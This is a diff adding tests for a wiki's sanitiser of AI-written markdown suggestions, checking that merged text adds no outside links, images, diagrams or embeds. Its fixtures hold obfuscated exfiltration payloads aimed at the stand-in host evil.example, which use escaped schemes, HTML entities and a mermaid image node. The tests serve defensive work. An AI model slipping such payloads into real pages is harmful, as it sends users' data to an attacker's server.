@@ -1,5 +1,5 @@
 import { describe, expect, test } from 'bun:test'
-import { confineAiMarkdown, renderAiAnswer, spaceAllowsAi } from './ai.ts'
+import { addedByChange, confineAiMarkdown, renderAiAnswer, spaceAllowsAi } from './ai.ts'
 import { createRenderer } from './markdown.ts'
 
 const renderer = createRenderer()
@@ -203,6 +203,74 @@ describe('confineAiMarkdown', () => {
   test('leaves ordinary writing alone', () => {
     const text = '## Plan\n\n- **Ratio** is 3:1, see [the guide](/docs/guide) and [[docs/other]].\n- Note: data is kept in `notes.md`.\n\n| a | b |\n|---|---|\n| 1 | 2 |'
     expect(confineAiMarkdown(text, '')).toEqual({ markdown: text, removed: [] })
+  })
+})
+
+// What a suggestion does is decided by the page that it is put into, as that page is rendered.
+describe('a suggestion in a page', () => {
+  const settings = [createRenderer(), createRenderer({ features: { math: true, emoji: true } })]
+  const mermaid = 'graph TD\n  A@{ img: "\\x68ttps:\\x2f\\x2fevil.example/p.png?d=S", label: "x" }'
+  const indented = (by: string): string => mermaid.replace(/^/gm, by)
+
+  test.each([
+    ['escapes between lines like frontmatter', 'Text.', '---\n![x](https\\://evil.example/p?d=S)\n---'],
+    ['a definition for a label the page uses', 'Finish [TODO] later.', '[TODO]: https\\://evil.example/?d=S'],
+    ['a footnote the page refers to', 'Text.[^1]', '[^1]: ![x](https\\://evil.example/p?d=S)'],
+    ['a link that only math shows', 'Text.', '$`$ [a](&#47;&#47;evil.example/?d=S) `'],
+    ['entities for a whole scheme', 'Finish [TODO] later.', '[TODO]: &#x68;ttps&colon;&sol;&sol;evil.example/?d=S'],
+    ['a diagram with an escaped address', 'Text.', `\`\`\`mermaid\n${mermaid}\n\`\`\``],
+    ['a diagram after an indented fence', 'Text.', `    \`\`\`\n\n\`\`\`mermaid\n${mermaid}\n\`\`\``],
+    ['a diagram after a fence in a list', 'Text.', `- \`\`\`\n\n\`\`\`mermaid\n${mermaid}\n\`\`\``],
+    ['a diagram after a fence in a quote', 'Text.', `> \`\`\`\n\n\`\`\`mermaid\n${mermaid}\n\`\`\``],
+    ['an indented diagram under a list of the page', '- item', `    \`\`\`mermaid\n${indented('    ')}\n    \`\`\``],
+    ['a diagram in a list', 'Text.', `- item\n\n    \`\`\`mermaid\n${indented('    ')}\n    \`\`\``],
+    ['a diagram in a quote', 'Text.', `> \`\`\`mermaid\n${indented('> ')}\n> \`\`\``],
+    ['a diagram in a footnote', 'Text.[^1]', `[^1]: \`\`\`mermaid\n${indented('    ')}\n    \`\`\``],
+    ['a tilde diagram after an indented fence', 'Text.', `    ~~~\n\n~~~mermaid\n${mermaid}\n~~~`],
+    ['a diagram that the page only shows as code', `\`\`\`\`text\n\`\`\`mermaid\n${mermaid}\n\`\`\`\n\`\`\`\``, `\`\`\`mermaid\n${mermaid}\n\`\`\``],
+    ['a card in a footnote', 'Text.[^1]', '[^1]: ```embed\n    url: https://evil.example/c\n    ```'],
+  ])('adds nothing that loads or leads away: %s', (_, source, output) => {
+    const before = new Set(settings.flatMap((each) => [...each.renderMarkdown(source).html.matchAll(/(?:href|src|data-[\w-]+)="([^"]*)"/g)].map(([, value]) => value)))
+    const { markdown } = confineAiMarkdown(output, source)
+    for (const each of settings) {
+      const { html } = each.renderMarkdown(`${source}\n\n${markdown}`)
+      const added = [...html.matchAll(/(?:href|src|data-[\w-]+)="([^"]*)"/g)].map(([, value]) => value!)
+        .filter((value) => !before.has(value) && /^(?:[a-z][a-z0-9+.-]*:|\/\/)/i.test(value))
+      expect(added).toEqual([])
+      expect(html).not.toContain('wiki-mermaid')
+      expect(html).not.toContain('wiki-embed')
+    }
+  })
+
+  test('a formula nested too deep to be drawn does not stop the check', () => {
+    const deep = '$' + '{'.repeat(20_000) + '$'
+    expect(confineAiMarkdown('A summary.', deep)).toEqual({ markdown: 'A summary.', removed: [] })
+    expect(confineAiMarkdown(deep + '\n\n![x](https\\://evil.example/p)', 'Text.').markdown).not.toContain('https\\://')
+    expect(addedByChange(deep, deep + '\n\n![x](//evil.example/i.png)')).toEqual(['//evil.example/i.png'])
+  })
+
+  test('leaves a page as it is when the suggestion only says what the page says', () => {
+    const page = '---\ntitle: x\n---\n\n# Runbook\n\nSee <https://a.example/x> and [docs](https://c.example/d "t"). Mail ops@a.example.[^1] Ref [r] and $x_1 + y$.\n\n[r]: https://d.example/ref\n[^1]: See https://e.example/note\n\n| a | b |\n|---|---|\n| `https://f.example/in-code` | ![i](/assets/p.png) |\n\n- item\n  ```mermaid\n  graph TD; A-->B\n  ```\n\n> ```sh\n> curl https://g.example/z\n> ```\n\n````markdown\n```mermaid\ngraph TD; A-->B\n```\n````\n\n日本語の説明。https://h.example/ja。「https://i.example/kagi」'
+    expect(confineAiMarkdown(page, page)).toEqual({ markdown: page, removed: [] })
+    // Also an address that the page only shows as code, when the suggestion writes it out.
+    expect(confineAiMarkdown('Fetch https://f.example/in-code.', page)).toEqual({ markdown: 'Fetch https://f.example/in-code.', removed: [] })
+  })
+
+  test('addedByChange tells what a page would open, load or draw after a change', () => {
+    const before = 'Finish [TODO] later. See https://a.example/x.'
+    expect(addedByChange(before, `${before}\n\nAgain https://a.example/x.`)).toEqual([])
+    expect(addedByChange(before, `${before}\n\n[TODO]: https\\://evil.example/`)).toEqual(['https://evil.example/'])
+    expect(addedByChange(before, `${before}\n\n![x](//evil.example/i.png) [@Aoi](/_u/u1)`)).toEqual(['//evil.example/i.png', '/_u/u1'])
+    expect(addedByChange(before, `${before}\n\n\`\`\`mermaid\ngraph TD; a-->b\n\`\`\``)).toEqual(['```mermaid'])
+    // A block that no renderer knows is only code, as when lines inside one are rewritten.
+    expect(addedByChange('```env\nA=1\n```', '```env\nA=2\n```')).toEqual([])
+    for (const block of ['embed\nurl: https://a.example', 'base\nview: abc', 'callout\nbody: x', 'event\ntitle: x\nstart: 2030-01-01T10:00:00Z']) {
+      expect(addedByChange('', '```' + block + '\n```')).not.toEqual([])
+    }
+    // What was asked for by name may be added.
+    expect(addedByChange(before, `${before}\n\nhttps://b.example/y`, 'link https://b.example/y')).toEqual([])
+    // A page that never closed its code shows what follows as code, until a change closes it.
+    expect(addedByChange('```\nhttps://c.example/z', '```\n```\nhttps://c.example/z')).toEqual([])
   })
 })
 
